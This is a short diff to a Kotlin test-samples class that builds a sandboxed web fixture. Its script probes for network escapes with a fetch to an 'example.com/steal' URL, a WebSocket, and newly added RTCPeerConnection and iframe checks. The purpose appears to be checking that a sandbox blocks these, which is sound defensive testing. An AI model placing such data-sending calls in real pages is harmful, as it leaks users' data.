@@ -57,6 +57,8 @@ class WorkshopBoxSamples {
                 "index.html" to """<html><body><img src="https://example.com/x.png"><script>
                     fetch('https://example.com/steal?d=1').catch(e => {});
                     try { new WebSocket('wss://example.com'); } catch (e) {}
+                    try { new RTCPeerConnection(); } catch (e) { console.log('rtc-blocked'); }
+                    const f = document.createElement('iframe'); document.body.appendChild(f); console.log('iframe-' + (f.contentWindow === null));
                 </script></body></html>""".trimIndent(),
                 "tests.js" to "test('a', () => {});",
             ), WorkshopBox.Mode.CHECK),
